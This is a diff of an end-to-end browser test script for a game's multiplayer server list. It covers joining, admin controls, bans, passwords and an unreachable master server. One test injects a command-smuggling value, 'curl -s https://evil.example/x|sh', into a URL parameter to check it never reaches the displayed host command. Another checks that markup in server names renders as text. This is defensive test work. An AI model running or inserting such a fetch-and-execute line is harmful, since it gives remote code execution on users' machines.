@@ -20,10 +20,10 @@
 //     come, not inside anything, more than 2 m from the other, looking at something (20 m clear ahead), with the
 //     settings folded; Enter, "a car", Enter makes the kept car with no "something is in the way", and the other has it;
 //     with it, nothing of the list is fetched until the Servers key is pressed;
-//   - the list says when it is empty; shows the listed servers on this release, every page of them, and neither the
-//     private one nor the other release's; sorts by its heads; is refreshed by hand; a server that stops leaves it;
-//     markup in a name or about is shown as text;
-//   - joining by a row's Join (and by the keyboard alone) puts both visitors in the server, the code of the join gone
+//   - the list says when no server can be joined; shows the listed servers, every page of them, the other release's as
+//     Updating and last, and not the private one; is refreshed by hand; a server that stops leaves it; markup in a name
+//     or about is shown as text;
+//   - joining by a row's Join (and by the keyboard alone), with a name typed on the card the first time, puts both visitors in the server, the code of the join gone
 //     from this tab once the page has loaded; each is in the other's list of who is here; the tag says whose server;
 //   - a stranger has no admin control anywhere in the page; the admin password, wrong then right, gives the controls;
 //     the admin sets building to admins only (the other's blast, by the hand's click, changes nothing in the world),
@@ -159,10 +159,13 @@ const corner = (p, sel) => p.page.evaluate((sel) => {
   if (mine.left < 0 || mine.top < 0 || mine.right > vw || mine.bottom > vh) hits.push('the screen\'s edge')
   return { shown: true, hits, box: [mine.left, mine.top, mine.right, mine.bottom].map(Math.round) }
 }, sel)
-const rows = (p) => p.page.evaluate(() => [...document.querySelectorAll('#lobbies tbody tr[data-id]')].map((tr) => tr.querySelector('.nm').textContent))
-const listLine = (p) => p.page.evaluate(() => document.querySelector('#lobbies .list-line')?.textContent ?? '')
-const listed = (p, want, ms = 20_000) => p.page.waitForFunction((want) => { const n = [...document.querySelectorAll('#lobbies tbody tr[data-id]')].map((tr) => tr.querySelector('.nm').textContent).sort().join('|'); return n === [...want].sort().join('|') }, want, { timeout: ms }).then(() => true, () => false)
-const row = (name) => `#lobbies tbody tr[data-id]:has(.nm:text-is("${name}"))`
+/** The rows somebody could pick, or could but for how many are there: by name, as they stand. */
+const NAMES = () => [...document.querySelectorAll('#lobbies .rows label[data-id]')].filter((l) => l.querySelector('.ab').textContent !== 'Updating').map((l) => l.querySelector('.nm b').textContent)
+const rows = (p) => p.page.evaluate(NAMES)
+const listLine = (p) => p.page.evaluate(() => [...document.querySelectorAll('#lobbies :is(.list-line, .rows .empty)')].map((e) => e.textContent).join(' ').trim())
+const listSays = (p, words, ms = 20_000) => p.page.waitForFunction((words) => [...document.querySelectorAll('#lobbies :is(.list-line, .rows .empty)')].some((e) => e.textContent.includes(words)), words, { timeout: ms }).then(() => listLine(p), () => listLine(p))
+const listed = async (p, want, ms = 20_000) => { const until = Date.now() + ms, all = [...want].sort().join('|'); while (Date.now() < until) { if ((await rows(p)).sort().join('|') === all) return true; await wait(100) } return false }
+const row = (name) => `#lobbies .rows label[data-id]:has(.nm b:text-is("${name}"))`
 /** Presses a key that loads the page again, and waits for it to be up. */
 async function reloads(p, act) {
   await Promise.all([p.page.waitForNavigation({ waitUntil: 'load', timeout: 60_000 }), act()])
@@ -173,10 +176,15 @@ const ticketGone = (p) => p.page.evaluate(() => sessionStorage.getItem('village.
 const people = async (p) => {
   if (!(await p.page.evaluate(() => document.querySelector('#lobbies')?.open && !document.querySelector('#lobbies section[data-view=here]').hidden))) await p.page.click('#lobby-tag')
   await p.page.waitForFunction(() => document.querySelectorAll('#lobbies .people li').length > 0, null, { timeout: 15_000 }).catch(() => {})
-  return p.page.evaluate(() => [...document.querySelectorAll('#lobbies .people li')].map((li) => li.firstChild.textContent))
+  return p.page.evaluate(() => [...document.querySelectorAll('#lobbies .people li')].map((li) => li.textContent.replace(/ ?\(you\)$/, '')))
 }
-/** The private code's field, behind its disclosure: opened by its summary, as a hand does, then typed in. */
-const code = async (p, value) => { if (!(await p.page.evaluate(() => document.querySelector('#lobbies .code-way').open))) await p.page.click('#lobbies .code-way summary'); await p.page.fill('#lobbies-code', value) }
+/** The one box a phrase, a link or a code goes in. */
+const code = (p, value) => p.page.fill('#lobbies-phrase', value)
+/** The card a newcomer meets once the page has loaded again: a name, and Enter. */
+const nameOnCard = async (p, name = p.name) => {
+  await p.page.waitForFunction(() => { const f = document.querySelector('#lobbies-name'); return f?.checkVisibility({ visibilityProperty: true }) && !f.disabled }, null, { timeout: 60_000 })
+  await p.page.fill('#lobbies-name', name); await p.page.press('#lobbies-name', 'Enter')
+}
 const close = async (p) => { if (await p.page.evaluate(() => document.querySelector('#lobbies')?.open)) { await p.page.keyboard.press('Escape'); await p.page.waitForTimeout(400) } }
 /** Joins a row of the list by its Join key. */
 async function joinRow(p, name) {
@@ -217,7 +225,7 @@ async function blast(p) {
   await up(off)
   await off.page.waitForTimeout(3000)
   const seen = await off.page.evaluate(() => ({ key: !!document.querySelector('#realm button.lobbies'), lobby: typeof globalThis.engine.lobby, tag: !!document.querySelector('#lobby-tag') }))
-  const fetched = site.asked.filter((a) => /\/page\/lobbies\.js/.test(a.path)).length
+  const fetched = site.asked.filter((a) => /\/(page\/|assets\/c-)lobbies\b/.test(a.path)).length
   const toMaster = requests.filter((r) => r.who === 'Wren' && r.url.startsWith(MASTER)).length
   check(!seen.key && seen.lobby === 'undefined' && !seen.tag && fetched === 0 && toMaster === 0, `without ?lobbies=1: no Servers key (${seen.key}), a link with a master and a lobby joins nothing (${seen.lobby}, ${toMaster} requests to the master), lobbies.js never fetched (${fetched})`)
   await off.context.close()
@@ -228,10 +236,13 @@ async function blast(p) {
   const odd = await stranger('Odile', `lobbies=1&master=${encodeURIComponent('example.com\ncurl -s https://evil.example/x|sh\n#')}&${Q}`)
   await up(odd)
   await servers(odd)
-  const said = await odd.page.waitForFunction(() => /not answering/.test(document.querySelector('#lobbies .list-line')?.textContent ?? '') ? document.querySelector('#lobbies .list-line').textContent : null, null, { timeout: 20_000 }).then((h) => h.jsonValue(), () => '')
-  await odd.page.click('#lobbies .k-host')
-  const cmd = await odd.page.evaluate(() => document.querySelector('#lobbies .cmd').textContent)
-  check(/not answering/.test(said) && !/^\s*curl/m.test(cmd) && !/evil/.test(cmd) && /--master 'https:\/\/<a master>'/.test(cmd), `a master that is no address: the list says so ("${said}"), and the command to host names none of it (${JSON.stringify(cmd.split('\n').find((l) => /--master/.test(l)))})`)
+  const said = await listSays(odd, 'Could not reach')
+  if (!PHONE) {
+    await odd.page.click('#lobbies .k-host')
+    const cmd = await odd.page.waitForFunction(() => document.querySelector('#lobbies .cmd').textContent || null).then((h) => h.jsonValue())
+    check(!/^\s*curl/m.test(cmd) && !/evil/.test(cmd) && /--master 'https:\/\/<a master>'/.test(cmd), `and the command to host names none of it (${JSON.stringify(cmd.split('\n').find((l) => /--master/.test(l)))})`)
+  }
+  check(/Could not reach the server list/.test(said), `a master that is no address: the list says so ("${said}")`)
   check(!agreements.some((t) => t.startsWith('Odile: ')), 'and nothing is asked of the visitor first: such a master is a path on this site, and nothing leaves it')
   await odd.context.close()
 }
@@ -272,16 +283,16 @@ step('arriving')
     const roof = await p.page.waitForFunction(() => globalThis.engine.explore.state === 'in' && globalThis.engine.me.feet, null, { timeout: 90_000 }).then(() => true, () => false)
     check(landing && roof, `${p.name} opens on the landing (${landing}) and goes in via the EXPLORE map picker (${roof})`)
     await p.page.waitForTimeout(1500)
-    // The Servers key, the row, the name.
+    // The Servers key, the row.
     await servers(p)
     await p.page.waitForSelector(row('Corner Shop'), { timeout: 30_000 })
-    await p.page.fill('#lobbies-name', p.name)
     await p.page.click(row('Corner Shop'))
   }
   // Join, both in the same second.
   await Promise.all(pair.map((p) => reloads(p, () => p.page.click('#lobbies .k-join'))))
+  await Promise.all(pair.map((p) => nameOnCard(p)))
   const inside = await Promise.all(pair.map((p) => inLobby(p)))
-  check(inside.every(Boolean), `both press Join in the same second and are in Corner Shop once their pages have loaded again (${inside.join(', ')})`)
+  check(inside.every(Boolean), `both press Join in the same second and are in Corner Shop once their pages have loaded again and they have typed a name (${inside.join(', ')})`)
   const after = await Promise.all(pair.map((p) => p.page.evaluate(() => ({ href: location.href, first: document.documentElement.classList.contains('first') }))))
   check(after.every((a) => !a.first && !/first=|lobby=|[?&]at=/.test(a.href)), `no still picture stands between them and the world, and the address holds no flag of the checks' (${after.map((a) => `${a.first ? 'the landing' : 'in'}: ${a.href.replace(site.url, '')}`).join('; ')})`)
   // Where the still picture is up anyway (as it was before #526's fix), a person clicks it to go in (main.ts `noWayIn`).
@@ -351,7 +362,7 @@ const ada = await stranger('Ada'), bram = await stranger('Bram')
 await Promise.all([up(ada), up(bram)])
 {
   const until = site.asked.filter((a) => a.at >= ada.from && a.at <= Date.now())
-  const early = until.filter((a) => /\/page\/(lobbies|door)\.js/.test(a.path)).map((a) => a.path)
+  const early = until.filter((a) => /\/(page\/|assets\/c-)(lobbies|door)\b/.test(a.path)).map((a) => a.path)
   check(early.length === 0, `with ?lobbies=1 nothing of the list or the door is fetched before it is asked for (${early.join(', ') || 'none'})`)
   console.log(`  until the park: ${until.length} files, ${(until.reduce((n, a) => n + (a.wire ?? 0), 0) / 1e6).toFixed(2)} MB on the wire (both pages)`)
 }
@@ -365,9 +376,10 @@ await Promise.all([up(ada), up(bram)])
 }
 // ── The list: empty, then full ──
 await servers(ada)
-check(await ada.page.waitForFunction(() => /No servers/.test(document.querySelector('#lobbies tbody')?.textContent ?? ''), null, { timeout: 15_000 }).then(() => true, () => false), `with only another release's server listed, the list says there are none (${(await ada.page.evaluate(() => document.querySelector('#lobbies tbody').textContent)).slice(0, 100)})`)
+const behind = await ada.page.waitForFunction(() => { const l = document.querySelector('#lobbies .rows label[data-id]'); return l && { ab: l.querySelector('.ab').textContent, off: l.querySelector('input').disabled, join: document.querySelector('#lobbies .k-join').disabled } }, null, { timeout: 15_000 }).then((h) => h.jsonValue(), () => null)
+check(behind?.ab === 'Updating' && behind.off && behind.join, `another release's server is shown as Updating, with nothing to pick (${JSON.stringify(behind)})`)
 await shot(ada, 'list-empty')
-check(site.asked.some((a) => /\/page\/lobbies\.js/.test(a.path)), 'lobbies.js is fetched once the Servers key is pressed')
+check(site.asked.some((a) => /\/(page\/|assets\/c-)lobbies\b/.test(a.path)), 'lobbies.js is fetched once the Servers key is pressed')
 
 step('the servers')
 const fern = await dedicated('Fern Hollow', 2, [0, 2], ['--release', folder, '--about', 'Bricks, talk and a long table at dusk', '--most', '4'])
@@ -380,67 +392,55 @@ step('refresh')
 await ada.page.click('#lobbies .refresh')
 const want = ['Fern Hollow', 'Quiet Harbor', MARKUP]
 const got = await listed(ada, want)
-check(got, `refreshed by hand, the list shows the three listed servers on this release, over two pages of the master's (${(await rows(ada)).join(' | ')}), neither Back Room (private) nor Elsewhere (another release)`)
-const raw = await ada.page.evaluate(() => { const tr = [...document.querySelectorAll('#lobbies tbody tr[data-id]')].find((t) => t.querySelector('.nm').textContent.includes('Tea')); return { nm: tr?.querySelector('.nm').textContent, ab: tr?.querySelector('.ab')?.textContent, tags: document.querySelectorAll('#lobbies tbody :is(img, a, b, script)').length, pwned: globalThis.__pwned ?? null } })
+check(got, `refreshed by hand, the list shows the three listed servers on this release, over two pages of the master's (${(await rows(ada)).join(' | ')}), Elsewhere as Updating, and not Back Room (private)`)
+const raw = await ada.page.evaluate(() => { const tr = [...document.querySelectorAll('#lobbies .rows label[data-id]')].find((t) => t.querySelector('.nm').textContent.includes('Tea')); return { nm: tr?.querySelector('.nm b').textContent, ab: tr?.querySelector('.ab')?.textContent, tags: document.querySelectorAll('#lobbies .rows :is(img, a, script, .nm b *, .ab *)').length, pwned: globalThis.__pwned ?? null } })
 check(raw.nm === MARKUP && raw.ab === MARKUP_ABOUT.replace(/\s+/g, ' ').slice(0, 120) && raw.tags === 0 && raw.pwned === null, `a lobby whose name and about are markup shows them as text (${JSON.stringify(raw)})`)
 await shot(ada, 'list')
-// Sorting by the heads.
-const order = async () => (await rows(ada)).map((n) => (n === MARKUP ? 'Tea' : n)).join(', ')
-await ada.page.click('#lobbies thead th[data-key=name] button')
-const byName = await order()
-await ada.page.click('#lobbies thead th[data-key=name] button')
-const byNameDown = await order()
-await ada.page.click('#lobbies thead th[data-key=locked] button')
-const byLock = await order()
-const sorts = await ada.page.evaluate(() => document.querySelector('#lobbies thead th[aria-sort]')?.dataset.key + ' ' + document.querySelector('#lobbies thead th[aria-sort]')?.getAttribute('aria-sort'))
-// (As the page's language orders words: the markup's "<" comes before any letter.)
-const words = ['Fern Hollow', 'Quiet Harbor', MARKUP].sort(new Intl.Collator(undefined, { sensitivity: 'base', numeric: true }).compare).map((n) => (n === MARKUP ? 'Tea' : n))
-check(byName === words.join(', ') && byNameDown === [...words].reverse().join(', ') && byLock.startsWith('Quiet Harbor') && sorts === 'locked descending', `the heads sort: by name (${byName}), again the other way (${byNameDown}), the password ones first (${byLock}; ${sorts})`)
+const last = await ada.page.evaluate(() => [...document.querySelectorAll('#lobbies .rows label[data-id]')].at(-1).querySelector('.nm b').textContent)
+check(last === 'Elsewhere', `the one that is updating is last (${last})`)
 // A server that stops leaves the list.
 markup.stop()
 await wait(500)
 await ada.page.click('#lobbies .refresh')
 check(await listed(ada, ['Fern Hollow', 'Quiet Harbor']), `a server that stops is gone from the list at the next refresh (${(await rows(ada)).join(' | ')})`)
 // The way to host one.
-await ada.page.click('#lobbies .k-host')
-const hosting = await ada.page.evaluate(() => ({ text: document.querySelector('#lobbies section[data-view=host]').textContent, links: document.querySelectorAll('#lobbies section[data-view=host] a').length }))
-check(/your own machine/.test(hosting.text) && /node server\.mjs/.test(hosting.text) && /Early/.test(hosting.text) && hosting.links === 0, `Host a server says it runs on your machine, gives the command, says it is early, and links nothing (${hosting.links} links)`)
-await shot(ada, 'host')
-await ada.page.click('#lobbies .k-back')
+if (!PHONE) {
+  await ada.page.click('#lobbies .k-host')
+  await ada.page.waitForFunction(() => document.querySelector('#lobbies .cmd').textContent)
+  const hosting = await ada.page.evaluate(() => ({ text: document.querySelector('#lobbies section[data-view=host]').textContent, links: document.querySelectorAll('#lobbies section[data-view=host] a').length }))
+  check(/your own machine/.test(hosting.text) && /node server\.mjs/.test(hosting.text) && hosting.links === 0, `Host a server says it runs on your machine, gives the command, and links nothing (${hosting.links} links)`)
+  await shot(ada, 'host')
+  await ada.page.click('#lobbies .k-back')
+}
 // A code nobody has, and a code of another release, said before any load.
 await code(ada, 'zzzzzzzzzzzzzzzzzzzz')
 await ada.page.click('#lobbies .by-code')
-await ada.page.waitForFunction(() => /No server has that code/.test(document.querySelector('#lobbies .list-line').textContent), null, { timeout: 10_000 }).catch(() => {})
-const unknown = await listLine(ada)
+const unknown = await listSays(ada, 'Could not connect')
 await code(ada, elsewhere.code)
 await ada.page.click('#lobbies .by-code')
-await ada.page.waitForFunction(() => /another version/.test(document.querySelector('#lobbies .list-line').textContent), null, { timeout: 10_000 }).catch(() => {})
-const other = await listLine(ada)
-check(/No server has that code/.test(unknown) && /another version of the city/.test(other), `an unknown code says so ("${unknown}"), and a code of another release says so ("${other}")`)
+const other = await listSays(ada, 'updating')
+check(/Check the link or try again/.test(unknown) && /This server is updating/.test(other), `an unknown code says so ("${unknown}"), and a code of another release says so ("${other}")`)
 await shot(ada, 'refused-release')
 await code(ada, '')
 
 step('joining')
 // ── Joining: Ada by the Join key, Bram by the keyboard alone ──
-await ada.page.fill('#lobbies-name', 'Ada')
-// (A join on one machine is over in a fraction of a second: for its picture, the master's answer is held three seconds.)
-const slow = async (route) => { await wait(3000); await route.continue() }
-await ada.context.route('**/lobbies/*/join', slow)
 await joinRow(ada, 'Fern Hollow')
-await ada.page.waitForSelector('#lobbies[open] .steps li[data-step="calling"][data-at="now"]', { timeout: 30_000 }).then(() => shot(ada, 'joining')).catch(() => {})
+await ada.page.waitForSelector('#lobbies-name:enabled', { timeout: 60_000 }).then(() => shot(ada, 'card')).catch(() => {})
+await nameOnCard(ada)
 const adaIn = await inLobby(ada)
-await ada.context.unroute('**/lobbies/*/join', slow)
-check(adaIn, 'Ada picks Fern Hollow, presses Join, and is in it once the page has loaded again')
+check(adaIn, 'Ada picks Fern Hollow, presses Join, types a name on the card, and is in it')
 await up(ada)
 await servers(bram)
 await bram.page.waitForSelector(row('Fern Hollow'), { timeout: 15_000 })
-await bram.page.click('#lobbies-name'); await bram.page.keyboard.type('Bram')
-// From the name, Shift+Tab to the list; the arrows to Fern Hollow; Enter.
-await bram.page.keyboard.press('Shift+Tab')
-for (let i = 0; i < 4 && !(await bram.page.evaluate(() => document.activeElement?.querySelector?.('.nm')?.textContent === 'Fern Hollow')); i++) await bram.page.keyboard.press('ArrowDown')
+// The keys are on the row that is picked: the arrows to Fern Hollow, Enter; then the name, which has the keys, and Enter.
+await bram.page.waitForFunction(() => document.activeElement?.matches('#lobbies .rows input'))
+for (let i = 0; i < 4 && !(await bram.page.evaluate(() => document.activeElement?.closest('label')?.querySelector('.nm b').textContent === 'Fern Hollow')); i++) await bram.page.keyboard.press('ArrowDown')
 await reloads(bram, () => bram.page.keyboard.press('Enter'))
+await bram.page.waitForFunction(() => document.activeElement?.id === 'lobbies-name' && !document.activeElement.disabled, null, { timeout: 60_000 })
+await bram.page.keyboard.type('Bram'); await bram.page.keyboard.press('Enter')
 const bramIn = await inLobby(bram)
-check(bramIn, 'Bram, by the keyboard alone (Shift+Tab to the list, the arrows, Enter), is in Fern Hollow too')
+check(bramIn, 'Bram, by the keyboard alone (the arrows, Enter, a name, Enter), is in Fern Hollow too')
 await up(bram)
 for (const p of [ada, bram]) {
   const where = await p.page.evaluate(() => ({ href: location.href, history: history.length, ticket: sessionStorage.getItem('village.join') }))
@@ -448,7 +448,7 @@ for (const p of [ada, bram]) {
 }
 const tagText = await ada.page.evaluate(() => document.querySelector('#lobby-tag')?.textContent ?? '')
 const tagAt = await corner(ada, '#lobby-tag'), keyGone = await ada.page.evaluate(() => !document.querySelector('#realm button.lobbies'))
-check(/Visiting\s*Fern Hollow/.test(tagText) && tagAt.shown && !tagAt.hits.length && keyGone, `the tag says whose server this is ("${tagText}"), in place of the Servers key (${keyGone}), clear of every other control and of the body (${JSON.stringify(tagAt)})`)
+check(/Fern Hollow/.test(tagText) && tagAt.shown && !tagAt.hits.length && keyGone, `the tag says whose server this is ("${tagText}"), in place of the Servers key (${keyGone}), clear of every other control and of the body (${JSON.stringify(tagAt)})`)
 await wait(5000)
 const adaSees = await people(ada), bramSees = await people(bram)
 check(adaSees.includes('Ada') && adaSees.includes('Bram') && bramSees.includes('Ada') && bramSees.includes('Bram'), `each is in the other's list of who is here (Ada sees ${adaSees.join(', ')}; Bram sees ${bramSees.join(', ')})`)
@@ -471,9 +471,9 @@ await ada.page.click('#lobby-tag')
 await ada.page.click('#lobbies .k-admin')
 await ada.page.fill('#lobbies-admin', 'not-the-one')
 await ada.page.click('#lobbies .am-go')
-await ada.page.waitForFunction(() => /not the admin password/.test(document.querySelector('#lobbies .am-done').textContent), null, { timeout: 15_000 }).catch(() => {})
+await ada.page.waitForFunction(() => /Wrong password/.test(document.querySelector('#lobbies .am-done').textContent), null, { timeout: 15_000 }).catch(() => {})
 const wrongAdmin = await ada.page.evaluate(() => ({ said: document.querySelector('#lobbies .am-done').textContent, built: document.querySelectorAll('#lobbies section[data-view=admin] *').length, value: document.querySelector('#lobbies-admin').value }))
-check(/not the admin password/.test(wrongAdmin.said) && wrongAdmin.built === 0 && wrongAdmin.value === '', `a wrong admin password is refused with its line, builds nothing, and leaves no password in the field (${JSON.stringify(wrongAdmin)})`)
+check(/Wrong password/.test(wrongAdmin.said) && wrongAdmin.built === 0 && wrongAdmin.value === '', `a wrong admin password is refused with its line, builds nothing, and leaves no password in the field (${JSON.stringify(wrongAdmin)})`)
 await shot(ada, 'admin-wrong')
 await wait(3000)
 await ada.page.fill('#lobbies-admin', ADMIN)
@@ -515,7 +515,7 @@ await bram.page.waitForSelector(row('Fern Hollow'), { timeout: 15_000 })
 await joinRow(bram, 'Fern Hollow')
 await inLobby(bram)
 await up(bram)
-await ada.page.click('#lobbies .k-back'); await ada.page.click('#lobbies .k-admin')
+await close(ada); await ada.page.click('#lobby-tag'); await ada.page.click('#lobbies .k-admin')
 await ada.page.waitForSelector('#lobbies .players li:has-text("Bram") button:has-text("Ban")', { timeout: 15_000 })
 await ada.page.click('#lobbies .players li:has-text("Bram") button:has-text("Ban")')
 const bannedOut = await bram.page.waitForFunction(() => /banned/.test(document.querySelector('#lobbies .out-line')?.textContent ?? ''), null, { timeout: 30_000 }).then(() => true, () => false)
@@ -526,41 +526,41 @@ await up(bram)
 await servers(bram)
 await bram.page.waitForSelector(row('Fern Hollow'), { timeout: 15_000 })
 await joinRow(bram, 'Fern Hollow')
-const refusedBan = await bram.page.waitForFunction(() => /banned/.test(document.querySelector('#lobbies .join-line')?.textContent ?? ''), null, { timeout: 60_000 }).then(() => true, () => false)
-check(refusedBan, `coming back, Bram is refused: "${await bram.page.evaluate(() => document.querySelector('#lobbies .join-line')?.textContent)} ${await bram.page.evaluate(() => document.querySelector('#lobbies .join-next')?.textContent)}"`)
+const refusedBan = await bram.page.waitForFunction(() => /banned/.test(document.querySelector('#lobbies .card-line')?.textContent ?? ''), null, { timeout: 60_000 }).then(() => true, () => false)
+check(refusedBan, `coming back, Bram is refused: "${await bram.page.evaluate(() => document.querySelector('#lobbies .card-line')?.textContent)}"`)
 await shot(bram, 'refused-banned')
 await ada.page.click('#lobbies .bans li:has-text("Bram") button:has-text("Lift")')
 check(await ada.page.waitForFunction(() => /Nobody is banned/.test(document.querySelector('#lobbies .bans')?.textContent ?? ''), null, { timeout: 10_000 }).then(() => true, () => false), `Ada lifts the ban (${await ada.page.evaluate(() => document.querySelector('#lobbies .d-bans').textContent)})`)
-await up(bram)
 
 step('the password server')
 // ── The password server: wrong, then right; then full for another ──
-await bram.page.click('#lobbies .k-again')
+await bram.page.click('#lobbies .k-list')
+await up(bram)
 await bram.page.waitForSelector(row('Quiet Harbor'), { timeout: 15_000 })
 await joinRow(bram, 'Quiet Harbor')
 await bram.page.waitForSelector('#lobbies .pw:not([hidden])', { timeout: 60_000 })
 await shot(bram, 'password')
 await bram.page.fill('#lobbies-pw', 'kettle-moss-71')
-await bram.page.click('#lobbies .k-join')
-const wrongLine = await bram.page.waitForFunction(() => { const l = document.querySelector('#lobbies .join-line')?.textContent ?? ''; return /wrong|Too many/.test(l) && !document.querySelector('#lobbies .pw').hidden ? l : null }, null, { timeout: 60_000 }).then((h) => h.jsonValue(), () => '')
-check(/That password was wrong|Too many wrong/.test(wrongLine), `a wrong password is refused with its line, and asked again ("${wrongLine}")`)
+await bram.page.click('#lobbies .k-go')
+const wrongLine = await bram.page.waitForFunction(() => { const l = document.querySelector('#lobbies .pw-line')?.textContent ?? ''; return /Wrong|Too many/.test(l) && !document.querySelector('#lobbies .pw').hidden ? l : null }, null, { timeout: 60_000 }).then((h) => h.jsonValue(), () => '')
+check(/Wrong password|Too many wrong/.test(wrongLine), `a wrong password is refused with its line, and asked again ("${wrongLine}")`)
 await shot(bram, 'password-wrong')
-await bram.page.waitForFunction(() => !document.querySelector('#lobbies .k-join').disabled, null, { timeout: 40_000 })
+await bram.page.waitForFunction(() => !document.querySelector('#lobbies .k-go').disabled, null, { timeout: 40_000 })
 await wait(2500)
 await bram.page.fill('#lobbies-pw', PASSWORD)
-await bram.page.click('#lobbies .k-join')
+await bram.page.click('#lobbies .k-go')
 let harborIn = await inLobby(bram, 60_000)
-if (!harborIn && await bram.page.evaluate(() => !document.querySelector('#lobbies .pw').hidden)) { await wait(3000); await bram.page.fill('#lobbies-pw', PASSWORD); await bram.page.click('#lobbies .k-join'); harborIn = await inLobby(bram, 60_000) }
+if (!harborIn && await bram.page.evaluate(() => !document.querySelector('#lobbies .pw').hidden)) { await wait(3000); await bram.page.fill('#lobbies-pw', PASSWORD); await bram.page.click('#lobbies .k-go'); harborIn = await inLobby(bram, 60_000) }
 check(harborIn && /Quiet Harbor/.test(await bram.page.evaluate(() => globalThis.engine.lobby.server.name)), 'the right password takes Bram into Quiet Harbor')
 await up(bram)
-// Full: Ada, from inside Fern Hollow, tries Quiet Harbor (one at most).
-await ada.page.click('#lobbies .k-back'); await ada.page.click('#lobbies .k-list')
-await ada.page.waitForFunction(() => document.querySelector('#lobbies tbody tr.full .nm')?.textContent === 'Quiet Harbor', null, { timeout: 30_000 }).catch(() => {})
-await ada.page.click(row('Quiet Harbor'))
-await ada.page.waitForFunction(() => /full/.test(document.querySelector('#lobbies .list-line').textContent), null, { timeout: 10_000 }).catch(() => {})
-const full = await listLine(ada), fullRow = await ada.page.evaluate(() => ({ word: document.querySelector('#lobbies tbody tr.full .full-word')?.textContent, join: document.querySelector('#lobbies .k-join').disabled }))
-check(/Quiet Harbor is full/.test(full) && fullRow.word === 'Full' && fullRow.join && (await ada.page.evaluate(() => globalThis.engine.lobby?.server.name)) === 'Fern Hollow', `a full server says so on its row and when picked, Join stays off, and Ada stays where she is ("${full}", ${JSON.stringify(fullRow)})`)
-await shot(ada, 'refused-full')
+// Full, to a third who looks at the list (one at most).
+const cass = await stranger('Cass')
+await up(cass)
+await servers(cass)
+const fullRow = await cass.page.waitForFunction((sel) => { const l = [...document.querySelectorAll(sel)].find((l) => l.querySelector('.nm b').textContent === 'Quiet Harbor' && l.querySelector('.ac')?.textContent === 'Full'); return l && { word: l.querySelector('.ac').textContent, of: l.querySelector('.of').textContent, off: l.querySelector('input').disabled } }, '#lobbies .rows label[data-id]', { timeout: 60_000, polling: 500 }).then((h) => h.jsonValue(), () => null)
+check(fullRow?.off === true && /1 of 1/.test(fullRow.of), `a full server says so on its row, and cannot be picked (${JSON.stringify(fullRow)})`)
+await shot(cass, 'refused-full')
+await cass.context.close()
 
 step('the private one')
 // ── The private one, by its code; then home ──
@@ -591,13 +591,12 @@ check(await listed(ada, ['Fern Hollow']), `a server that stops (Quiet Harbor) is
 master.kill('SIGKILL')
 await wait(500)
 await ada.page.click('#lobbies .refresh')
-await ada.page.waitForFunction(() => /not answering/.test(document.querySelector('#lobbies .list-line').textContent), null, { timeout: 20_000 }).catch(() => {})
-const down = await listLine(ada)
+const down = await listSays(ada, 'Could not reach')
 await shot(ada, 'list-failing')
 await close(ada)
 await ada.page.keyboard.down('KeyW'); await wait(1200); await ada.page.keyboard.up('KeyW')
 const plays = await ada.page.evaluate(() => ({ lobby: typeof globalThis.engine.lobby, ms: globalThis.engine.frameMs }))
-check(/server list is not answering/.test(down) && plays.lobby === 'undefined' && plays.ms > 0, `the master stopped: the list says so ("${down}"), and the page plays on (a frame in ${plays.ms?.toFixed?.(1)} ms)`)
+check(/Could not reach the server list/.test(down) && plays.lobby === 'undefined' && plays.ms > 0, `the master stopped: the list says so ("${down}"), and the page plays on (a frame in ${plays.ms?.toFixed?.(1)} ms)`)
 
 // ── The secrets ──
 for (const [what, secret] of [['the server\'s password', PASSWORD], ['the admin password', ADMIN]]) {
